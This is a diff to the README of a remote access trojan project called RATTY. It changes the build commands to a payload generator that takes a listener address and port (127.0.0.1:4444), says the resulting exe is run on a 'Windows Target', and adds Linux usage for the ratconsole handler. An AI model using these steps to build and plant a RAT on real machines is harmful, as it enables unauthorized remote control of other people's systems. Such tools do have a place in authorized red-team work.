@@ -13,10 +13,11 @@ liability for misuse or damage caused by improper or unlawful use of this softwa
 ## Prepare RATTY :rat:
 ```bash
 mkdir build; cd build
-mkdir ratty; cd ratty
-LHOST=127.0.0.1 LPORT=4444 cmake ../../ && make ratty
+cmake ../ && make ratgen
+cd bin
+./ratgen -l 127.0.0.1 -p 4444
 ```
-To activate RATTY, simply execute the exe on a Windows Host via:
+To activate RATTY, simply execute the exe on a Windows Target via:
 ```powershell
 .\ratty.exe
 ```
@@ -28,6 +29,11 @@ mkdir ratconsole; cd ratconsole
 cmake ../../src/handler && make ratconsole
 ```
 To use the Handler:
+For Windows users
 ```powershell
 .\ratconsole.exe -l 127.0.0.1 -p 4444
+```
+For Linux users
+```powershell
+./ratconsole -l 127.0.0.1 -p 4444
 ```
